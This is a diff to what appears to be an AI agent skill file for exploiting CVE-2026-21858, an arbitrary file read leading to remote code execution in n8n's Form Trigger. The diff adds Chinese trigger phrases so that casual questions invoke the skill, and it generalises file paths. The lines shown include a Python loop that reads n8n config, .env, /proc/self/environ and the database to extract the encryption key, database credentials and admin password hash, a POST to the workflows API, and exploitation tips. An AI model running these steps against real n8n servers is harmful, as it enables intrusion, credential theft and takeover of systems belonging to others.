@@ -1,5 +1,6 @@
 ---
 name: n8n-form-trigger-rce
+aliases: ["表单触发能读服务器文件", "工作流平台打命令执行", "webhook那接口能利用吗", "低代码平台读文件怎么读"]
 description: "Use when n8n workflow automation. File read + RCE."
 ---
 # CVE-2026-21858 n8n Form Trigger Arbitrary File Read + RCE
@@ -39,8 +40,8 @@ print(content)
 ### Step 2: Extract secrets
 ```python
 # Read n8n config
-for f in ['/home/n8n/.n8n/config', '/home/n8n/.n8n/.env',
-          '/proc/self/environ', '/home/n8n/.n8n/database.sqlite']:
+for f in ['<WORKDIR>/.n8n/config', '<WORKDIR>/.n8n/.env',
+          '/proc/self/environ', '<WORKDIR>/.n8n/database.sqlite']:
     # ... same file read technique
     pass
 # Extract: N8N_ENCRYPTION_KEY, DB credentials, admin password hash
@@ -71,5 +72,5 @@ requests.post(f'{TARGET}/rest/workflows',
 - Form Trigger must be active (workflow enabled with form node)
 - `formWaitingUrl` has a timeout — fetch quickly after POST
 - n8n runs as `n8n` user (uid 1000), not root
-- SQLite DB path varies: ~/.n8n/database.sqlite or /home/n8n/.n8n/
+- SQLite DB path varies: ~/.n8n/database.sqlite or <WORKDIR>/.n8n/
 - Source: EQSTLab/CVE-2026-21858
